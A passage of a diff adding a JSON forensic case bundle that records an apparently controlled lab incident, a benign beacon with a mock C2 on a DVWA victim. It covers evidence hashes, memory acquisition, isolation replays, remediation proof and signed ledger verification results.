+      "hash_kind": "file_sha256",
+      "bytes": 5567,
+      "present": true,
+      "stage_id": "remediation",
+      "time": null,
+      "note": "ledger seq 7 · entry_hash 9b1c05f739ad88939718035669de4d3fb53c404c33406790cb3577b239707d58",
+      "excerpt": null,
+      "match": null,
+      "file_sha256": null
+    },
+    {
+      "id": "ev:receipt:stage-replay.json",
+      "kind": "stage_receipt",
+      "label": "Stage receipt stage-replay.json",
+      "path": "stage-replay.json",
+      "sha256": "0981ab132ce011d3010bba801061ed6c15b27b85bb5a0d695262618be8a624ea",
+      "hash_kind": "file_sha256",
+      "bytes": 6519,
+      "present": true,
+      "stage_id": "replay",
+      "time": null,
+      "note": "ledger seq 5 · entry_hash 87abcee205a5d8dc04a6e929f5a6198323aaf1e2e94f40a949632f59672282d1",
+      "excerpt": null,
+      "match": null,
+      "file_sha256": null
+    },
+    {
+      "id": "ev:file:summary.json",
+      "kind": "case_artifact",
+      "label": "Case artifact — summary.json",
+      "path": "summary.json",
+      "sha256": "30b62992aa3948cfc2c8b37f74e4bb719747e6e6dba930dce2bd5c3672885f05",
+      "hash_kind": "file_sha256",
+      "bytes": 33132,
+      "present": true,
+      "stage_id": null,
+      "time": null,
+      "note": null,
+      "excerpt": null,
+      "match": null,
+      "file_sha256": null
+    },
+    {
+      "id": "ev:file:summary.md",
+      "kind": "case_artifact",
+      "label": "Case artifact — summary.md",
+      "path": "summary.md",
+      "sha256": "bf3cb0ebac092ea35655bbf758dbef595446aabd68b96d5832b9f811f4ede5d8",
+      "hash_kind": "file_sha256",
+      "bytes": 3981,
+      "present": true,
+      "stage_id": null,
+      "time": null,
+      "note": null,
+      "excerpt": null,
+      "match": null,
+      "file_sha256": null
+    },
+    {
+      "id": "ev:file:tamper/ledger-tampered.jsonl",
+      "kind": "tamper_fixture",
+      "label": "Tamper self-check fixture — tamper/ledger-tampered.jsonl",
+      "path": "tamper/ledger-tampered.jsonl",
+      "sha256": "3e3ef4300f658ab382b84a4612de90f0d0afdc81cbc3eb022479a0796e0e118f",
+      "hash_kind": "file_sha256",
+      "bytes": 26041,
+      "present": true,
+      "stage_id": "self-checks",
+      "time": null,
+      "note": "negative-control ledger copy used by the recorded tamper/truncation self-checks; not the case ledger",
+      "excerpt": null,
+      "match": null,
+      "file_sha256": null
+    },
+    {
+      "id": "ev:file:tamper/ledger-truncated.jsonl",
+      "kind": "tamper_fixture",
+      "label": "Tamper self-check fixture — tamper/ledger-truncated.jsonl",
+      "path": "tamper/ledger-truncated.jsonl",
+      "sha256": "fe81c4c2174cf27c6b2aef01de4ee6eefdefac5ad2de2b64f8449ae0052cc7c9",
+      "hash_kind": "file_sha256",
+      "bytes": 20773,
+      "present": true,
+      "stage_id": "self-checks",
+      "time": null,
+      "note": "negative-control ledger copy used by the recorded tamper/truncation self-checks; not the case ledger",
+      "excerpt": null,
+      "match": null,
+      "file_sha256": null
+    },
+    {
+      "id": "ev:file:verify.json",
+      "kind": "case_artifact",
+      "label": "Case artifact — verify.json",
+      "path": "verify.json",
+      "sha256": "4d2161740ed903f679e97a2b2e87f971396388bac7c969dac36494249c210606",
+      "hash_kind": "file_sha256",
+      "bytes": 453,
+      "present": true,
+      "stage_id": null,
+      "time": null,
+      "note": null,
+      "excerpt": null,
+      "match": null,
+      "file_sha256": null
+    },
+    {
+      "id": "ev:dump-metadata",
+      "kind": "memory_dump_metadata",
+      "label": "Acquired memory dump (metadata only — raw dump not included)",
+      "path": "(memory dump not included in bundle)",
+      "sha256": "4f311005b6e0b4fa736217e72f923fdfa03a601987f7b857820c8ef27b6144d7",
+      "hash_kind": "recorded_sha256",
+      "bytes": 2143338528,
+      "present": false,
+      "stage_id": "acquisition",
+      "time": null,
+      "note": "Raw memory dump is deliberately excluded (no raw memory downloads); hash and size are recorded.",
+      "excerpt": null,
+      "match": null,
+      "file_sha256": null
+    }
+  ],
+  "records": {
+    "note": "Records are reconstructed strictly from recorded case artifacts. Missing raw logs are stated explicitly; nothing is inferred or invented.",
+    "request_response": [],
+    "request_response_total_recorded": null,
+    "branches": [
+      {
+        "id": "branch:r1",
+        "label": "R1 — isolated branch (fresh network, egress none)",
+        "branch": "r1",
+        "outcome": "witness",
+        "result": "blocked",
+        "expected": "blocked (0 answered)",
+        "attempts": 3,
+        "answered": 0,
+        "status": "pass",
+        "egress": "eth0=none",
+        "network": "fresh isolated network per run (twin-iso-r<run>-<ts>)",
+        "twin_ids": [
+          "mch_67eb95f6a4ed80fcfdb6"
+        ],
+        "matched_records": [
+          "r1: attempts=3, answered=0"
+        ],
+        "missing_records": [
+          "raw attempt log lines (only attempt_log_sha256 recorded)"
+        ],
+        "duplicate_records": [],
+        "note": null,
+        "evidence_ids": [
+          "ev:ledger:seq:5",
+          "ev:receipt:stage-replay.json"
+        ]
+      },
+      {
+        "id": "branch:r2",
+        "label": "R2 — control branch (mock-C2 network, egress all)",
+        "branch": "r2",
+        "outcome": "control",
+        "result": "answered",
+        "expected": "answered (> 0)",
+        "attempts": 5,
+        "answered": 8,
+        "status": "pass",
+        "egress": "eth0=all",
+        "network": "p1-open",
+        "twin_ids": [
+          "mch_dbc4dda8d93d7fef407a"
+        ],
+        "matched_records": [
+          "r2: attempts=5, answered=8"
+        ],
+        "missing_records": [
+          "raw attempt log lines (only attempt_log_sha256 recorded)"
+        ],
+        "duplicate_records": [],
+        "note": null,
+        "evidence_ids": [
+          "ev:ledger:seq:5",
+          "ev:receipt:stage-replay.json"
+        ]
+      },
+      {
+        "id": "branch:r1b",
+        "label": "R1b — same-network probe (mock-C2 network, egress none)",
+        "branch": "r1b",
+        "outcome": "witness-same-network",
+        "result": "answered",
+        "expected": "answered (> 0)",
+        "attempts": 5,
+        "answered": 7,
+        "status": "pass",
+        "egress": "eth0=none",
+        "network": "p1-open",
+        "twin_ids": [
+          "mch_29cb77760ae6b7bd227d"
+        ],
+        "matched_records": [
+          "r1b: attempts=5, answered=7"
+        ],
+        "missing_records": [
+          "raw attempt log lines (only attempt_log_sha256 recorded)"
+        ],
+        "duplicate_records": [],
+        "note": "Egress rules are outbound-internet only; R1b on the same network as the mock C2 still reaches it.",
+        "evidence_ids": [
+          "ev:ledger:seq:5",
+          "ev:receipt:stage-replay.json"
+        ]
+      },
+      {
+        "id": "branch:patched-proof-twin",
+        "label": "Patched proof twin (from remediated point)",
+        "branch": "patched",
+        "outcome": "patched",
+        "result": "beacon_absent_app_200",
+        "expected": "beacon absent, app 200",
+        "attempts": 1,
+        "answered": 0,
+        "status": "pass",
+        "egress": "eth0=none",
+        "network": "twin network",
+        "twin_ids": [
+          "mch_ce1813d83804fd62b854"
+        ],
+        "matched_records": [
+          "probe_patched_raw: pid=none bin=no cron=no app=200"
+        ],
+        "missing_records": [
+          "full guest command output beyond probe line (only probe_output_sha256 recorded)"
+        ],
+        "duplicate_records": [],
+        "note": "zero file blocks of /opt/beacon/beacon, /tmp/beacon, /var/log/twin-beacon.log, /tmp/persistence.sh; stop beacon; zero free memory (MemAvailable - 160 MiB); remove the files + /etc/cron.d/twin-beacon; drop_caches",
+        "evidence_ids": [
+          "ev:ledger:seq:7",
+          "ev:receipt:stage-remediate.json"
+        ]
+      },
+      {
+        "id": "branch:unpatched-rollback-twin",
+        "label": "Unpatched rollback twin (from original point)",
+        "branch": "unpatched",
+        "outcome": "unmodified",
+        "result": "beacon_present_app_200",
+        "expected": "beacon present, app 200",
+        "attempts": 1,
+        "answered": 1,
+        "status": "pass",
+        "egress": "eth0=none",
+        "network": "twin network",
+        "twin_ids": [
+          "mch_8008219e53e6f53bcfb2"
+        ],
+        "matched_records": [
+          "probe_unpatched_raw: pid=13461 bin=yes cron=yes app=200"
+        ],
+        "missing_records": [
+          "full guest command output beyond probe line (only probe_output_sha256 recorded)"
+        ],
+        "duplicate_records": [],
+        "note": "unpatched twin forked from the retained pre-fix point reproduces the finding (beacon present, app 200)",
+        "evidence_ids": [
+          "ev:ledger:seq:7",
+          "ev:receipt:stage-remediate.json"
+        ]
+      }
+    ],
+    "first_divergence": {
+      "present": true,
+      "branch": "r2",
+      "label": "R1 vs R2",
+      "detail": "R1 (fresh network, egress none) recorded 0 answered; R2 (mock-C2 network, egress all) recorded 8 ACK lines; R1b (same network as mock C2, egress none) recorded 7 ACK lines. First branch to diverge from R1's blocked result: R2, then R1b (egress none does not isolate same-network peers).",
+      "fields": {
+        "r1_answered": 0,
+        "r2_answered": 8,
+        "r1b_answered": 7,
+        "r1_attempts": 3,
+        "r2_attempts": 5,
+        "r1b_attempts": 5
+      },
+      "evidence_ids": [
+        "ev:ledger:seq:5"
+      ]
+    },
+    "missing_records": [
+      "raw mock-C2 / attempt log lines (bundle carries attempt_log_sha256 = 04b3e19465b45e0b33e2b39ebdb7f3d66f17e8579f9d21672fb824d8b0e885b6 only)",
+      "Volatility/YARA output files (analysis outputs recorded as sha256 hashes only in analysis payload)",
+      "raw memory dump (excluded by design; hash/size recorded)",
+      "case private key (excluded by design; never included)"
+    ],
+    "duplicate_records": [
+      "not assessed: raw attempt log content is not in the bundle"
+    ],
+    "replay_not_run": false
+  },
+  "outcomes": [
+    {
+      "id": "outcome:capture",
+      "stage_id": "capture",
+      "label": "Capture point from live original",
+      "status": "pass",
+      "state": "RECORDED",
+      "summary": "pause 5 ms · point ready 2319 ms · pin wait 15156 ms",
+      "evidence_ids": [
+        "ev:ledger:seq:1",
+        "ev:receipt:stage-capture.json"
+      ]
+    },
+    {
+      "id": "outcome:fork-acquisition",
+      "stage_id": "fork-acquisition",
+      "label": "Fork acquisition twin (fresh network, egress none)",
+      "status": "pass",
+      "state": "RECORDED",
+      "summary": "fork start 207 ms · disk copy 15 ms · eth0=none",
+      "evidence_ids": [
+        "ev:ledger:seq:2",
+        "ev:receipt:stage-fork.json"
+      ]
+    },
+    {
+      "id": "outcome:isolation-probe",
+      "stage_id": "isolation-probe",
+      "label": "Isolation probes on acquisition fork",
+      "status": "pass",
+      "state": "RECORDED",
+      "summary": "5/5 probes as expected on fresh network with egress none",
+      "evidence_ids": [
+        "ev:ledger:seq:2",
+        "ev:receipt:stage-fork.json"
+      ]
+    },
+    {
+      "id": "outcome:acquisition",
+      "stage_id": "acquisition",
+      "label": "Acquire memory inside fork (AVML)",
+      "status": "pass",
+      "state": "RECORDED",
+      "summary": "avml 0.21.0 · 2143338528 B · AVML wall 48441 ms · copy-out 10729 ms",
+      "evidence_ids": [
+        "ev:ledger:seq:3",
+        "ev:receipt:stage-acquire.json",
+        "ev:dump-metadata"
+      ]
+    },
+    {
+      "id": "outcome:coverage",
+      "stage_id": "coverage",
+      "label": "Memory coverage manifest (coverage.json)",
+      "status": "not-run",
+      "state": "NOT RUN",
+      "summary": "coverage.json / coverage_ok not recorded in this case (pre-hardening acquisition payload)",
+      "evidence_ids": []
+    },
+    {
+      "id": "outcome:analysis",
+      "stage_id": "analysis",
+      "label": "Analyse memory (Volatility 3 + YARA)",
+      "status": "pass",
+      "state": "RECORDED",
+      "summary": "ground truth match · wall 71711 ms · peak RSS 2107988 KiB · analyst twin-b",
+      "evidence_ids": [
+        "ev:ledger:seq:4",
+        "ev:receipt:stage-analyze.json"
+      ]
+    },
+    {
+      "id": "outcome:replay",
+      "stage_id": "replay",
+      "label": "Branching replay (R1 / R2 / R1b)",
+      "status": "pass",
+      "state": "RECORDED",
+      "summary": "differential 1/1 runs · R1 0/3 answered · R2 8/5 · R1b 7/5",
+      "evidence_ids": [
+        "ev:ledger:seq:5",
+        "ev:receipt:stage-replay.json"
+      ]
+    },
+    {
+      "id": "outcome:containment",
+      "stage_id": "containment",
+      "label": "Contain original (cut outbound internet)",
+      "status": "pass",
+      "state": "RECORDED",
+      "summary": "egress all → none in 12 ms · curl blocked_timeout · DNS nxdomain · original HTTP 200 · outbound-only (peer reachable=True)",
+      "evidence_ids": [
+        "ev:ledger:seq:6",
+        "ev:receipt:stage-contain.json"
+      ]
+    },
+    {
+      "id": "outcome:remediation",
+      "stage_id": "remediation",
+      "label": "Prove remediation in twin (patched vs unpatched)",
+      "status": "pass",
+      "state": "RECORDED",
+      "summary": "patched `beacon_absent_app_200` vs unpatched `beacon_present_app_200` · original untouched=True · rollback=True",
+      "evidence_ids": [
+        "ev:ledger:seq:7",
+        "ev:receipt:stage-remediate.json"
+      ]
+    },
+    {
+      "id": "outcome:cold-boot-proof",
+      "stage_id": "cold-boot-proof",
+      "label": "Cold-boot clean-memory proof (fresh zeroed RAM, no --point)",
+      "status": "not-run",
+      "state": "NOT RUN",
+      "summary": "pre-hardening case: warm-reboot YARA proof recorded (diagnostic), cold-boot proof not recorded",
+      "evidence_ids": []
+    },
+    {
+      "id": "outcome:self-checks",
+      "stage_id": "self-checks",
+      "label": "Negative-control self-checks (tamper, truncation, #2966 marker guard)",
+      "status": "pass",
+      "state": "RECORDED",
+      "summary": "tamper=pass; truncation=pass",
+      "evidence_ids": [
+        "ev:file:tamper/ledger-tampered.jsonl",
+        "ev:file:tamper/ledger-truncated.jsonl"
+      ]
+    },
+    {
+      "id": "outcome:controls",
+      "stage_id": "controls",
+      "label": "Recorded control checks (isolation, provenance, verify, tamper)",
+      "status": "not-run",
+      "state": "NOT RUN",
+      "summary": "no controls.log in this case directory",
+      "evidence_ids": []
+    },
+    {
+      "id": "outcome:anchor",
+      "stage_id": "anchor",
+      "label": "RFC 3161 external timestamp anchor",
+      "status": "not-run",
+      "state": "NOT RUN",
+      "summary": "no checkpoint.tsr / checkpoint.anchor.json in this case — checkpoint is signed but not externally timestamped",
+      "evidence_ids": []
+    }
+  ],
+  "verification": {
+    "state": "unanchored",
+    "reason_code": "anchor_absent",
+    "reason": "ledger chain, checkpoint signature and Merkle root verify, but no RFC 3161 external anchor is present (checkpoint is signed but not externally timestamped)",
+    "result": {
+      "verifier": "viewer/verify.py",
+      "verifier_version": 1,
+      "schema": "virtax-twin.case-bundle/v1",
+      "state": "unanchored",
+      "reason_code": "anchor_absent",
+      "reason": "ledger chain, checkpoint signature and Merkle root verify, but no RFC 3161 external anchor is present (checkpoint is signed but not externally timestamped)",
+      "checks": [
+        {
+          "id": "bundle_schema",
+          "label": "Bundle schema",
+          "status": "pass",
+          "detail": "virtax-twin.case-bundle/v1 v1"
+        },
+        {
+          "id": "ledger_present",
+          "label": "Ledger present",
+          "status": "pass",
+          "detail": "8 lines"
+        },
+        {
+          "id": "pubkey_present",
+          "label": "Pinned public key present",
+          "status": "pass",
+          "detail": "ec23fcac01d559a196fe06d44bc2c4e465f98a3469fd0811db7af70e81202cbb"
+        },
+        {
+          "id": "checkpoint_present",
+          "label": "Checkpoint present",
+          "status": "pass",
+          "detail": "checkpoint.json"
+        },
+        {
+          "id": "pubkey_pin",
+          "label": "Out-of-band public key pin",
+          "status": "pass",
+          "detail": "bundle key ec23fcac01d559a1… matches out-of-band pin"
+        },
+        {
+          "id": "artifact_hashes",
+          "label": "Embedded artifact hashes",
+          "status": "pass",
+          "detail": "embedded ledger/anchor hashes match declared hashes"
+        },
+        {
+          "id": "ledger_parse",
+          "label": "Ledger JSON / schema",
+          "status": "pass",
+          "detail": "8 entries parsed; strict schema"
+        },
+        {
+          "id": "payload_canonical",
+          "label": "TCJ payload canonical",
+          "status": "pass",
+          "detail": "all payloads are TCJ v1 (no floats)"
+        },
+        {
+          "id": "payload_hash",
+          "label": "Payload hashes",
+          "status": "pass",
+          "detail": "all payload hashes match"
+        },
+        {
+          "id": "entry_hash",
+          "label": "Entry body hashes",
+          "status": "pass",
+          "detail": "all entry body hashes match"
+        },
+        {
+          "id": "entry_key",
+          "label": "Entries signed by pinned key",
+          "status": "pass",
+          "detail": "all entries carry pinned key ec23fcac01d559a1…"
+        },
+        {
+          "id": "entry_signature",
+          "label": "Ed25519 entry signatures",
+          "status": "pass",
+          "detail": "8/8 Ed25519 signatures valid"
+        },
+        {
+          "id": "ledger_chain",
+          "label": "Hash chain (seq / prev / case)",
+          "status": "pass",
+          "detail": "seq 0..7 contiguous; prev chain intact; case dvwa-beacon-1798592155"
+        },
+        {
+          "id": "checkpoint_schema",
+          "label": "Checkpoint schema",
+          "status": "pass",
+          "detail": "v=1, strict schema"
+        },
+        {
+          "id": "checkpoint_hash",
+          "label": "Checkpoint hash",
+          "status": "pass",
+          "detail": "checkpoint_hash 9c3c2205d982a4f9… recomputed"
+        },
+        {
+          "id": "checkpoint_signature",
+          "label": "Checkpoint Ed25519 signature",
+          "status": "pass",
+          "detail": "Ed25519 signature valid under pinned key"
+        },
+        {
+          "id": "checkpoint_tree",
+          "label": "Checkpoint tree size / head",
+          "status": "pass",
+          "detail": "tree_size 8 == entries; head_seq 7; head_hash matches; case matches"
+        },
+        {
+          "id": "tail_truncation",
+          "label": "Tail coverage / truncation",
+          "status": "pass",
+          "detail": "all 8 entries covered by checkpoint (no missing/extra tail)"
+        },
+        {
+          "id": "merkle_root",
+          "label": "Merkle root",
+          "status": "pass",
+          "detail": "root e6ab5adeb4f2722e… recomputed from 8 leaves"
+        },
+        {
+          "id": "merkle_inclusion",
+          "label": "Merkle inclusion proofs",
+          "status": "pass",
+          "detail": "RFC 6962 inclusion proofs verified for seq 0..7"
+        },
+        {
+          "id": "anchor_present",
+          "label": "RFC 3161 external anchor",
+          "status": "absent",
+          "detail": "no RFC 3161 anchor in bundle",
+          "code": "anchor_absent"
+        },
+        {
+          "id": "anchor_signature",
+          "label": "TSA CMS signature",
+          "status": "absent",
+          "detail": "no external anchor",
+          "code": "anchor_absent"
+        }
+      ],
+      "ledger": {
+        "present": true,
+        "path": "ledger.jsonl",
+        "sha256": "9e1888b569782a1ad88a534ea5d6086711c21bf972e0a7a9af17d1ba84790bf9"
+      },
+      "checkpoint": {
+        "present": true,
+        "path": "checkpoint.json",
+        "sha256": "6545415ccf735059d5334f167f989d59b1835a126907277adf55925f5096c1e3",
+        "tree_size": 8,
+        "head_seq": 7,
+        "head_hash": "9b1c05f739ad88939718035669de4d3fb53c404c33406790cb3577b239707d58",
+        "root": "e6ab5adeb4f2722e49dc5fc97c4fd6d441d43869c1b09fe03b42250d89556953",
+        "time": "2026-12-30T01:02:22Z",
+        "checkpoint_hash": "9c3c2205d982a4f9a38c4fd9a2eb8b3bdd25b969234b74e092c4355f69bc1ccb",
+        "case": "dvwa-beacon-1798592155"
+      },
+      "pubkey": {
+        "present": true,
+        "path": "case.pub",
+        "sha256": "9254e70985a97d9936e5b8d857c2506cd9947a3eeb4f9fe42837e59d1ae0909e",
+        "pinned": "ec23fcac01d559a196fe06d44bc2c4e465f98a3469fd0811db7af70e81202cbb",
+        "fingerprint": "ec397a6b30e4c65f"
+      },
+      "anchor": {
+        "present": false,
+        "state": "absent",
+        "kind": null,
+        "tsr_path": null,
+        "tsr_sha256": null,
+        "manifest_path": null,
+        "reason_code": "anchor_absent"
+      },
+      "pins": {
+        "pubkey": "ec23fcac01d559a196fe06d44bc2c4e465f98a3469fd0811db7af70e81202cbb",
+        "pubkey_fingerprint": "ec397a6b30e4c65f",
+        "tsa_roots": []
+      },
+      "openssl_command": null,
+      "entries": 8,
+      "case": "dvwa-beacon-1798592155",
+      "head_hash": "9b1c05f739ad88939718035669de4d3fb53c404c33406790cb3577b239707d58",
+      "merkle_root": "e6ab5adeb4f2722e49dc5fc97c4fd6d441d43869c1b09fe03b42250d89556953",
+      "tsa_signature_verified": false,
+      "head_seq": 7
+    },
+    "ledger": {
+      "present": true,
+      "path": "ledger.jsonl",
+      "sha256": "9e1888b569782a1ad88a534ea5d6086711c21bf972e0a7a9af17d1ba84790bf9",
+      "bytes": 26040,
+      "content": "{\"actor\":\"twin-incident\",\"case\":\"dvwa-beacon-1798592155\",\"entry_hash\":\"8fb171b00cdd5f334678f1b0cff5b65dfde2b44e4708a1badee1bf2e60dccdd4\",\"key\":\"ec23fcac01d559a196fe06d44bc2c4e465f98a3469fd0811db7af70e81202cbb\",\"kind\":\"case.open\",\"payload\":{\"cluster_version\":\"The cluster runs build 8879778c328afbbf.\\nIt applies changes by rules 14.\",\"control_network\":\"p1-open\",\"host\":\"twin-b\",\"mock_c2\":\"p1-c2\",\"mock_c2_machine_id\":\"mch_703568cfcdbe9bee80b0\",\"preflight\":{\"mock_c2\":{\"ip\":\"10.64.0.2\",\"machine_id\":\"mch_703568cfcdbe9bee80b0\",\"name\":\"p1-c2\",\"network\":\"p1-open\",\"phase\":\"running\",\"port\":4444,\"tcp_connect_from_host\":\"ok\"},\"preflight_ok\":true,\"rules_path\":\"scenario/rules/twin_beacon.yar\",\"rules_sha256\":\"76aa63d9cffaaf09781155c37142808b3a10006d69b3d828850dcaef36f8e8d0\",\"rules_sha256_matches_p1_recorded\":false,\"rules_sha256_matches_repo_recorded\":true,\"scenario_rules_sha_match\":true,\"victim\":{\"beacon_pid\":\"13461\",\"beacon_process\":\"beacon\",\"beacon_sha256\":\"ee17247ab5777b52bf10b442805322c0bddcbde1134fa88487dd6e2f5136a2d3\",\"cron_sha256\":\"c5cc2d3cb172970dbc847606a29b01c338b5decfc0110287a3a35f1d8f6b8d49\",\"guest_transport\":\"ssh\",\"health_url\":\"http://10.64.0.3:8080/login.php\",\"http_from_host\":\"200\",\"ip\":\"10.64.0.3\",\"machine_id\":\"mch_f2803f3e902f7cb7a5de\",\"name\":\"p1-victim\",\"phase\":\"running\",\"scenario_beacon_sha_match\":true,\"scenario_cron_sha_match\":true}},\"scenario\":\"dvwa-beacon\",\"scenario_file\":\"scenario/ground_truth.json\",\"scenario_label\":\"controlled scenario on EFI Debian 13 victim — benign beacon, mock C2, DVWA, never real malware\",\"tool\":\"twin incident\",\"twin_version\":\"0.1.0\",\"victim\":\"p1-victim\",\"victim_machine_id\":\"mch_f2803f3e902f7cb7a5de\",\"virtax_version\":\"0.1.26\"},\"payload_hash\":\"7bb933bd7a022afc7886692dd1ab23dce693dc105f7b1e56df5a9d811ad704ae\",\"prev\":\"0000000000000000000000000000000000000000000000000000000000000000\",\"seq\":0,\"sig\":\"711ae2c62f54551291c99a8228273dd4fa0e3170e7f8c6a1d9c3afcd66b64d03275dc4adc57fbae2d1b1f52d7806491a94fb3d2e33c2ed59c14b9cc79806f90c\",\"time\":\"2026-12-30T00:55:55Z\",\"v\":1}\n{\"actor\":\"twin-incident\",\"case\":\"dvwa-beacon-1798592155\",\"entry_hash\":\"febafc23c4a6840434e6842f434bc59e7e8997b49bdc1fc39aa5aa61ae1929cb\",\"key\":\"ec23fcac01d559a196fe06d44bc2c4e465f98a3469fd0811db7af70e81202cbb\",\"kind\":\"point.captured\",\"payload\":{\"capture_pause_ms\":5,\"disks\":[{\"disk\":\"dsk_aa633baa2ea951b8ee40\",\"name\":\"boot\"},{\"disk\":\"dsk_183e5fbe417568365cd2\",\"name\":\"seed\"}],\"event_anchor\":{\"events_seen\":9,\"first_at\":6942,\"last_at\":6960,\"last_what\":\"changed\",\"source\":\"vx cluster events --json\"},\"guard\":{\"held_guard\":{\"checked\":true,\"machines\":2,\"path\":\"/var/lib/virtax/worker/held.json\",\"region_collisions\":0,\"target_regions\":1,\"target_unsure\":false},\"host_module_reloads\":0,\"one_marked_machine_per_worker\":true,\"other_marked_running\":[],\"running_machines\":2},\"guest_transport\":\"ssh\",\"made\":\"2026-12-30T00:55:55.713721618Z\",\"marker_file\":\"/dev/shm/twin-provenance-TWINPROV_1e8ae0c908e2af474b1949c4f0e3b02e\",\"marker_pid\":16051,\"marker_planted\":true,\"marker_readback_ok\":true,\"marker_token\":\"TWINPROV_1e8ae0c908e2af474b1949c4f0e3b02e\",\"name\":\"incident-1798592155\",\"of_machine\":\"mch_f2803f3e902f7cb7a5de\",\"pinned\":{\"on\":[],\"waiting\":\"worker-0 is fetching it\",\"workers\":1},\"pinned_wait_ms\":15156,\"point_id\":\"pnt_e2db69a6cb7fbf71d1cb\",\"point_ready_ms\":2319,\"point_wait_call_ms\":2313,\"ready\":true,\"shape\":{\"cpus\":2,\"devices\":[{\"disk\":\"dsk_1a0ef973e5e2e5919c37\",\"kind\":\"block\",\"name\":\"boot\"},{\"disk\":\"dsk_6552d45c9d1e6b5c2fcc\",\"kind\":\"block\",\"name\":\"seed\"},{\"address\":\"10.64.0.3\",\"egress\":true,\"kind\":\"net\",\"name\":\"eth0\",\"names\":[],\"network\":\"net_ac8aa2ccad3936ac84b9\"}],\"kind\":\"efi\",\"memory\":2147483648,\"most\":{\"cpus\":2,\"memory\":2147483648}},\"worker\":\"worker-0\"},\"payload_hash\":\"7f96d23d1b9f6dbe80000991f76e411c8e076173dd980c10b166ed67bf97bc3f\",\"prev\":\"8fb171b00cdd5f334678f1b0cff5b65dfde2b44e4708a1badee1bf2e60dccdd4\",\"seq\":1,\"sig\":\"3e7a3979f1b9c6372900ec5c2433b3ad3caa4a097fdc6393d3395b6493fc659c722d215e423cad5f664d79e5fab7b5a7875dee9b40ef3a2b0e0a3b7bffd5510f\",\"time\":\"2026-12-30T00:56:13Z\",\"v\":1}\n{\"actor\":\"twin-incident\",\"case\":\"dvwa-beacon-1798592155\",\"entry_hash\":\"46a18ad8173c45ae8b2638c03fac9c8843a3634c825ac1d44d29aba12d4b97cd\",\"key\":\"ec23fcac01d559a196fe06d44bc2c4e465f98a3469fd0811db7af70e81202cbb\",\"kind\":\"fork.created\",\"payload\":{\"address\":\"10.64.0.4\",\"allow_non_none\":false,\"boot_disk_id\":\"dsk_aa633baa2ea951b8ee40\",\"control_plane_eth0_egress\":false,\"disk_copy_id\":\"dsk_41233ace1de0bfbf7daa\",\"disk_copy_ids\":{\"boot\":\"dsk_41233ace1de0bfbf7daa\",\"seed\":\"dsk_b9038b7f12598ec9ebbe\"},\"disk_copy_ms\":15,\"egress\":\"eth0=none\",\"event_anchor\":{\"events_seen\":5,\"first_at\":6963,\"last_at\":6968,\"last_what\":\"changed\",\"source\":\"vx cluster events --json\"},\"guest_ready_ms\":1542,\"guest_transport\":\"ssh\",\"isolation_checks\":{\"dns_example_com\":\"FAIL\",\"local_service\":\"OK HTTP/1.1 200 OK\",\"peer_10.64.0.2:4444\":\"FAIL\",\"tcp_1.1.1.1:443\":\"FAIL\",\"tcp_1.1.1.1:80\":\"FAIL\"},\"network_created\":true,\"network_id\":\"net_4e31e108eeeb73895882\",\"network_name\":\"twin-acq-iso-1798592155\",\"point_id\":\"pnt_e2db69a6cb7fbf71d1cb\",\"start_latency_ms\":207,\"twin_id\":\"mch_fa0043969cce0d947ccd\",\"worker\":\"worker-0\"},\"payload_hash\":\"3a36a16b75d57a4f37ae25065f49609798f8ceca2ad018320ced9b521986e4bd\",\"prev\":\"febafc23c4a6840434e6842f434bc59e7e8997b49bdc1fc39aa5aa61ae1929cb\",\"seq\":2,\"sig\":\"6d7b584dce7cc03e2c9fd3902380770a34a791f2ec22e1affdd74000b0d1c6ae37e3d5f4b67d5df0cee6a4c9c1c4a70478613a4882b724c0b0ee7af9c0234c0f\",\"time\":\"2026-12-30T00:56:24Z\",\"v\":1}\n{\"actor\":\"twin-incident\",\"case\":\"dvwa-beacon-1798592155\",\"entry_hash\":\"22a8ecea52dcdb765d981e92d4a79ce551781843875c0172eadaa4e075290a3d\",\"key\":\"ec23fcac01d559a196fe06d44bc2c4e465f98a3469fd0811db7af70e81202cbb\",\"kind\":\"acquisition\",\"payload\":{\"copyout_ms\":10729,\"dump_path\":\"/home/boxd/cases/inc-2/evidence/mem.lime\",\"ended_at\":\"2026-12-30T00:57:15Z\",\"fork_id\":\"mch_fa0043969cce0d947ccd\",\"guest_ready_ms\":295,\"guest_transport\":\"ssh\",\"hash_match\":true,\"in_fork_path\":\"/var/tmp/mem-twin.lime\",\"la57_flag\":false,\"la57_lines\":0,\"marker_counts\":{\"TWINPROV_1e8ae0c908e2af474b1949c4f0e3b02e\":5},\"marker_occurrences\":5,\"marker_token\":\"TWINPROV_1e8ae0c908e2af474b1949c4f0e3b02e\",\"other_marker_occurrences\":0,\"other_markers_checked\":0,\"other_markers_found\":[],\"point_id\":\"pnt_e2db69a6cb7fbf71d1cb\",\"proc_version\":\"Linux version 6.12.122+deb13-cloud-amd64 (debian-kernel@lists.debian.org) (x86_64-linux-gnu-gcc-14 (Debian 14.2.0-19) 14.2.0, GNU ld (GNU Binutils for Debian) 2.44) #1 SMP PREEMPT_DYNAMIC Debian 6.12.122-1 (2026-12-15)\",\"provenance_marker_ok\":true,\"sha256_in_fork\":\"4f311005b6e0b4fa736217e72f923fdfa03a601987f7b857820c8ef27b6144d7\",\"sha256_out_of_fork\":\"4f311005b6e0b4fa736217e72f923fdfa03a601987f7b857820c8ef27b6144d7\",\"size_bytes\":2143338528,\"size_in_fork_bytes\":2143338528,\"source\":\"/proc/kcore\",\"started_at\":\"2026-12-30T00:56:26Z\",\"tool\":\"avml\",\"tool_sha256\":\"e75597dcdcaaa8475fdc61643effb050f72aaa9cff677c7271386a9781bf4460\",\"tool_size_bytes\":7581584,\"tool_version\":\"0.21.0\",\"upload_ms\":692,\"wall_ms\":48441,\"worker\":\"worker-0\"},\"payload_hash\":\"e11b003b7b5730ae04929c25678344c2596492523ff712746001543f67de22ed\",\"prev\":\"46a18ad8173c45ae8b2638c03fac9c8843a3634c825ac1d44d29aba12d4b97cd\",\"seq\":3,\"sig\":\"eb876cedb09036969e411c2c4ac6b6dc8673e58eab254cd23b8f29268183d210d5c92d9b43d079f4ff27145415b67add4c436a94f7c078e0296fdb2735b8a900\",\"time\":\"2026-12-30T00:57:30Z\",\"v\":1}\n{\"actor\":\"twin-incident\",\"case\":\"dvwa-beacon-1798592155\",\"entry_hash\":\"877a08d2ffdf1f11932f3111d9088a73a53ea2d7ff33f03544c83d0ce315e90a\",\"key\":\"ec23fcac01d559a196fe06d44bc2c4e465f98a3469fd0811db7af70e81202cbb\",\"kind\":\"analysis\",\"payload\":{\"analyst_location\":\"boxd-host (twin-b); 